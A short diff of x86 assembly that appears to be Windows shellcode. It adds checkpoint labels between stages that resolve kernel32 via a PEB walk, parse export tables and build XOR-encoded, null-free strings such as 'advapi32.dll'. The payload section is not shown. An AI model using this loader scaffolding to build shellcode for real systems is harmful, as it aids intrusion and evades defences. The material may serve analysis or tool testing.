@@ -140,12 +140,14 @@ main:
     mov  ecx, 0x01010301
     xor  ecx, 0x01010101
     sub  esp, ecx
+ckpt_stack_ready:
 
     ; Bootstrap: find kernel32 via PEB walk
     call find_module
     call get_export_directory
     call get_export_tables
     call save_export_context
+ckpt_peb_done:
 
 ; -- kernel32.dll (peb) --------------------------------------------
 
@@ -207,6 +209,8 @@ main:
     mov  [ebp-0x30], eax
     add  esp, 0x10
 
+ckpt_api_ready:
+
 ; -- String Construction --
 
 ; --- advapi_dll: "advapi32.dll" (mov) ---
@@ -235,10 +239,14 @@ main:
     xor  eax, 0x01010101  ; decode -> 0x00657865
     mov  [edi+0x4], eax
 
+ckpt_strings_done:
+
 ; -- Structure Initialization --
 
 ; --- CHAR_BUFFER_128 at [ebp-0x180] (0x80 bytes) ---
 ; No initialization template available for CHAR_BUFFER_128.
+
+ckpt_structs_done:
 
 ; -- Payload --
 
